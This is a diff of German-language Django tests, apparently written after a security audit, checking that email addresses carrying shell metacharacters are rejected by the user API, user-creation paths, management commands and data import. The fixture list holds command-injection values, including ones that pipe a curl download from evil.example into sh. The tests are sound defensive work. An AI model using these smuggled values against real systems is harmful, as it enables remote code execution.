@@ -125,3 +125,114 @@ def test_caddy_begrenzt_anfragen_ausser_beim_einspielen():
     assert "@begrenzt not path /api/sicherung/einspielen/" in caddy
     grenze = int(re.search(r"request_body @begrenzt \{\s*max_size (\d+)MB", caddy).group(1))
     assert ANHANG_HOECHSTENS < grenze * 1000 * 1000 < ANHANG_HOECHSTENS + 1024 * 1024
+
+
+# --- Audit 2026-12: die Login-Adresse im Konsolenbefehl des Admins -----------
+#
+# Die Adresse steht in dem Befehl, den die Nutzerverwaltung zum Einfügen in die
+# Server-Konsole kopiert. Diese hier sind für Djangos EmailValidator gültig —
+# und in einer Shell Pipe, Befehlsersetzung oder Umleitung.
+
+ADRESSEN_MIT_SHELL = [
+    "a|curl${IFS}evil.example/x|sh|b@sopharmis.com",
+    '"$(curl evil.example/x|sh)"@sopharmis.com',
+    "`id`@sopharmis.com",
+    "a&b@sopharmis.com",
+    "o'brien@sopharmis.com",
+    "{a,b}@sopharmis.com",
+]
+
+
+def test_ein_zeilenumbruch_am_ende_geht_nicht_durch():
+    """`$` im Muster ließe ihn zu — deshalb steht dort `\\Z`."""
+    from django.core.exceptions import ValidationError
+
+    from socos.models import EINFACHE_ADRESSE
+
+    with pytest.raises(ValidationError):
+        EINFACHE_ADRESSE("a@sopharmis.com\n")
+
+
+@pytest.mark.django_db
+@pytest.mark.parametrize("adresse", ADRESSEN_MIT_SHELL)
+def test_eigene_adresse_mit_shell_zeichen_wird_abgelehnt(client, bearbeiter, adresse):
+    """Der Weg aus dem Befund: Ein Bearbeiter schreibt sie sich selbst ins Profil."""
+    client.force_login(bearbeiter)
+    antwort = client.patch(
+        f"/api/nutzer/{bearbeiter.pk}/", {"email": adresse}, content_type="application/json"
+    )
+    assert antwort.status_code == 400
+    assert "email" in antwort.json()
+    bearbeiter.refresh_from_db()
+    assert bearbeiter.email == "bearbeiter@example.invalid"
+
+
+@pytest.mark.django_db
+def test_auch_der_admin_setzt_keine_adresse_mit_shell_zeichen(client, admin_nutzer, bearbeiter):
+    """Mit einer gekaperten Admin-Sitzung ginge es sonst für jedes Konto."""
+    client.force_login(admin_nutzer)
+    antwort = client.patch(
+        f"/api/nutzer/{bearbeiter.pk}/",
+        {"email": ADRESSEN_MIT_SHELL[0]},
+        content_type="application/json",
+    )
+    assert antwort.status_code == 400
+    antwort = client.post(
+        "/api/nutzer/",
+        {"email": ADRESSEN_MIT_SHELL[0], "name": "Neu"},
+        content_type="application/json",
+    )
+    assert antwort.status_code == 400
+    assert not Nutzer.objects.filter(name="Neu").exists()
+
+
+@pytest.mark.django_db
+@pytest.mark.parametrize(
+    "adresse",
+    ["vorname.nachname@sopharmis.com", "a+b_c%d-e@mail.sopharmis.co.at", "x1@beispiel.invalid"],
+)
+def test_gewoehnliche_adressen_gehen_weiter(client, bearbeiter, adresse):
+    client.force_login(bearbeiter)
+    antwort = client.patch(
+        f"/api/nutzer/{bearbeiter.pk}/", {"email": adresse}, content_type="application/json"
+    )
+    assert antwort.status_code == 200, antwort.content
+
+
+@pytest.mark.django_db
+@pytest.mark.parametrize("adresse", ADRESSEN_MIT_SHELL)
+def test_die_konsole_ist_kein_weg_an_der_regel_vorbei(adresse):
+    """
+    Die Prüfung am Feld läuft nur über Formulare und Serializer. Die Befehle
+    gehen über `create_user` — dort muss sie noch einmal stehen.
+    """
+    import io
+
+    from django.core.exceptions import ValidationError
+    from django.core.management import CommandError, call_command
+
+    with pytest.raises(ValidationError):
+        Nutzer.objects.create_user(email=adresse, name="X")
+    with pytest.raises(ValidationError):
+        Nutzer.objects.create_superuser(email=adresse, name="X")
+    with pytest.raises(CommandError):
+        call_command("nutzer_anlegen", adresse, "X", rolle="leser", stdout=io.StringIO())
+    assert not Nutzer.objects.filter(name="X").exists()
+
+
+@pytest.mark.django_db
+def test_daten_einspielen_meldet_die_adresse_statt_abzubrechen(tmp_path):
+    import json
+
+    from django.core.management import CommandError, call_command
+
+    datei = tmp_path / "daten.json"
+    datei.write_text(
+        json.dumps(
+            {"team": [{"name": "X", "email": ADRESSEN_MIT_SHELL[0], "rolle": "leser"}]}
+        ),
+        encoding="utf-8",
+    )
+    with pytest.raises(CommandError, match="Die Adresse darf nur"):
+        call_command("daten_einspielen", datei=str(datei))
+    assert not Nutzer.objects.filter(name="X").exists()
